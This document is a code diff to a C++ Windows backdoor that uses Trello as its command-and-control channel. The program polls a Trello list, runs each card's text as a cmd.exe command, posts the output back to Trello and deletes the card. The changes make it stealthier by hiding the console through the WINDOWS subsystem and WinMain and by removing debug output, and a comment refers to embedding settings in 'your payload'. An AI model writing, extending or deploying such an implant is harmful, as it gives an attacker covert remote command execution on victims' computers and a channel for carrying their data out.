@@ -5,6 +5,8 @@
 #include <thread>
 #include <chrono>
 #include <iostream>
+#pragma comment(linker, "/SUBSYSTEM:WINDOWS")
+
 // cmd.exe writes to standard output and standard error into the pipe, and the parent process reads those bytes directly using ReadFile(). This is how ExecCommand() captures the output as a std::string that can later be sent back through the Trello API.
 
 // --- Configuration (embed these in your payload) ---
@@ -119,20 +121,14 @@ void DeleteCommandCard(const std::string& cardId) {
     HttpDelete(L"api.trello.com", wDeletePath.c_str());
 }
 
-int main() {
-    // Hide console window (optional)
-    ShowWindow(GetConsoleWindow(), SW_HIDE);
+int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
 
     while (true) {
         // 1. Fetch open cards from Commands list
-        std::cout << "Fetching commands from Trello...\n";
         std::string listPath = "/1/lists/" + COMMANDS_LIST_ID + "/cards?filter=open";
-
-        std::cout << "List path: " << listPath << "\n";
 
         std::wstring wListPath = BuildPath(listPath);
         std::string cardsJson = HttpGet(L"api.trello.com", wListPath.c_str());
-        std::cout << "Cards JSON: " << cardsJson << "\n";
         if (cardsJson.empty()) {
             std::this_thread::sleep_for(std::chrono::seconds(5));
             continue;
@@ -141,20 +137,14 @@ int main() {
         // Extract card IDs and names (commands)
         std::vector<std::string> cardIds   = JsonExtractArrayStrings(cardsJson, "id");
 
-        std::cout << "Card IDs: ";
         for (const auto& id : cardIds) std::cout << id << " ";
-        std::cout << "\n";
 
         std::vector<std::string> cardNames = JsonExtractArrayStrings(cardsJson, "name");
 
-        std::cout << "Card Names: ";
         for (const auto& name : cardNames) std::cout << name << " ";
-        std::cout << "\n";
 
         std::vector<std::string> cardDescs = JsonExtractArrayStrings(cardsJson, "desc");
-        std::cout << "Card Descriptions: ";
         for (const auto& desc : cardDescs) std::cout << desc << " ";
-        std::cout << "\n";
 
         if (!cardIds.empty()) {
             // Process the first card only (oldest? depends on Trello order; we can sort by position later)
@@ -163,15 +153,12 @@ int main() {
 
             // 2. Execute the command
 
-            std::cout << "Executing command: " << command << "\n";
             std::string result = ExecCommand(command);
 
             // 3. Post result to Results list
-            std::cout << "Posting results back to Trello...\n";
             PostResults(command, result);
 
             // 4. Delete the command card
-            std::cout << "Deleting command card: " << cmdId << "\n";
             DeleteCommandCard(cmdId);
         }
 
